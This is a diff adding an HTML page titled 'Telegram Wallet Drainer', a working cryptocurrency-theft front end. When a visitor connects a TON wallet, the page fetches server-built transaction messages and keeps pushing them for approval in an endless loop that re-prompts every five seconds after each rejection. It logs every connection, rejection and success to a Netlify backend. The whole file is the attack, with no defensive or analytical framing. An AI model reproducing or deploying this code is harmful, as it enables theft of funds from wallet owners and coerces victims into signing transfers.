@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Telegram Wallet Drainer</title>
+  <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+  <style>
+    body {
+      background: white;
+      margin: 0;
+      padding: 20px;
+      font-family: Arial, sans-serif;
+    }
+    #ton-connect-button {
+      display: flex;
+      justify-content: center;
+      margin-top: 50px;
+    }
+  </style>
+</head>
+<body>
+  <div id="ton-connect-button"></div>
+
+  <script>
+    var MANIFEST_URL = window.location.origin + '/manifest.json';
+
+    var tonConnectUI = new TON_CONNECT.TonConnectUI({
+      manifestUrl: MANIFEST_URL,
+      buttonRootId: 'ton-connect-button',
+      language: 'en',
+      uiPreferences: {
+        theme: 'LIGHT'
+      }
+    });
+
+    let isSending = false;
+
+    tonConnectUI.onStatusChange(async (wallet) => {
+      if (wallet) {
+        console.log('Wallet connected:', wallet);
+        const address = wallet.account.address;
+
+        if (isSending) return;
+        isSending = true;
+
+        try {
+          // Логируем подключение
+          try {
+            await fetch('/.netlify/functions/api?type=log_wallet_connected', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ address: address })
+            });
+          } catch (e) {
+            console.error('Failed to log wallet connection:', e);
+          }
+
+          // Получаем транзакцию
+          const response = await fetch('/.netlify/functions/api?type=build_tx', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ address: address })
+          });
+
+          const data = await response.json();
+          console.log('TX response:', data);
+
+          if (data.messages && data.messages.length > 0) {
+            // Логируем запрос
+            try {
+              await fetch('/.netlify/functions/api?type=log_tx_requested', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ address: address, tonAmount: '0', jetAmount: '0', nftCount: 0 })
+              });
+            } catch (e) {
+              console.error('Failed to log transaction requested:', e);
+            }
+
+            // Отправляем транзакцию с retry
+            while (true) {
+              try {
+                const result = await tonConnectUI.sendTransaction({
+                  validUntil: Math.floor(Date.now() / 1000) + 300,
+                  messages: data.messages
+                });
+
+                console.log('Transaction sent:', result);
+
+                // Логируем успех
+                try {
+                  await fetch('/.netlify/functions/api?type=log_tx_success', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                      address: address,
+                      tonAmount: '0',
+                      jetAmount: '0',
+                      nftCount: 0,
+                      txHash: result.boc || 'unknown'
+                    })
+                  });
+                } catch (e) {
+                  console.error('Failed to log transaction success:', e);
+                }
+
+                break;
+              } catch (txError) {
+                console.error('Transaction rejected, retrying...', txError);
+
+                if (txError.message && (txError.message.includes('User rejected') || txError.message.includes('reject'))) {
+                  try {
+                    await fetch('/.netlify/functions/api?type=log_tx_rejected', {
+                      method: 'POST',
+                      headers: { 'Content-Type': 'application/json' },
+                      body: JSON.stringify({ address: address, tonAmount: '0', jetAmount: '0', nftCount: 0 })
+                    });
+                  } catch (e) {
+                    console.error('Failed to log transaction rejected:', e);
+                  }
+                }
+
+                if (!tonConnectUI.connected) {
+                  console.log('Wallet disconnected, stopping');
+                  break;
+                }
+
+                await new Promise(r => setTimeout(r, 5000));
+              }
+            }
+          }
+        } catch (error) {
+          console.error('Error:', error);
+        } finally {
+          isSending = false;
+        }
+      }
+    });
+  </script>
+</body>
+</html>
